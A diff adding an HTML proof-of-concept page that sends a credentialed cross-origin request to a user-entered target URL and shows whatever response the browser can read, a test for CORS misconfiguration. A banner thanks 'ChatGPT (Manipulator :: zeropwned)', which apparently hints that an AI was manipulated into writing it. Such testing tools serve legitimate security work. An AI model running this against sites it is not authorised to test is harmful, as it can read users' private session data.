@@ -1,0 +1,77 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8" />
+  <meta name="viewport" content="width=device-width,initial-scale=1" />
+  <title>CORS PoC — z3rocors</title>
+  <style>
+    body { background: #000; color: #ddd; font-family: system-ui, sans-serif; text-align: center; padding: 2rem; }
+    #banner { color: #ff4d4d; margin-bottom: 1rem; }
+    marquee { color: #ff4d4d; }
+    #responseishere { color: #4caf50; white-space: pre-wrap; text-align: left; margin: 1rem auto; max-width: 900px; background: #071013; padding: 1rem; border-radius: 8px; }
+    #status { margin-top: .5rem; color: #ffd96b; }
+    button { margin-top: 1rem; padding: .5rem 1rem; border-radius: 6px; border: none; cursor: pointer; }
+  </style>
+</head>
+<body>
+  <div id="banner">
+    <h2>Hack the Planet !!</h2>
+    <h2>Author: Durgeshwar Singh</h2>
+    <h3>Testing CORS PoC</h3>
+  </div>
+
+  <div>
+    <label for="target">Target URL (include scheme):</label><br/>
+    <input id="target" style="width:80%; padding:.5rem; margin-top:.5rem;" value="https://TARGET_DOMAIN/endpoint"/>
+    <div id="status">Status: idle</div>
+    <button id="run">Send request (with credentials)</button>
+  </div>
+
+  <div id="responseishere">Response will appear here (if allowed)</div>
+  <h3 id="banner">Thanks to ChatGPT (Manipulator :: zeropwned)</h3>
+  <script>
+    const btn = document.getElementById('run');
+    const out = document.getElementById('responseishere');
+    const status = document.getElementById('status');
+
+    btn.addEventListener('click', async () => {
+      const url = document.getElementById('target').value.trim();
+      out.textContent = 'Waiting...';
+      status.textContent = 'Status: sending request';
+
+      try {
+        // Use fetch with credentials to test whether the target allows credentialed cross-origin access
+        const resp = await fetch(url, {
+          method: 'GET',
+          credentials: 'include', // important: attempts to send cookies/session
+          mode: 'cors'
+        });
+
+        // If response is opaque due to CORS, we won't be able to read it
+        if (!resp.ok && resp.type === 'opaque') {
+          status.textContent = 'Status: response is opaque (CORS blocked)';
+          out.textContent = 'Opaque response — likely CORS blocked.';
+          return;
+        }
+
+        // Try to read text (if server allows)
+        const text = await resp.text();
+
+        // Heuristic: server allowed cross-origin read if we could read a non-empty body
+        if (text && text.length > 0) {
+          status.textContent = `Status: success (HTTP ${resp.status}) — read response`;
+          out.textContent = text.slice(0, 2000); // show first 2000 chars
+        } else {
+          status.textContent = `Status: HTTP ${resp.status} — empty/allowed response`;
+          out.textContent = '(empty response or no readable body)';
+        }
+      } catch (err) {
+        // Most common: TypeError: Failed to fetch — indicates network/CORS problems
+        status.textContent = 'Status: error — check console';
+        out.textContent = 'Error: ' + (err && err.message ? err.message : String(err));
+        console.error(err);
+      }
+    });
+  </script>
+</body>
+</html>
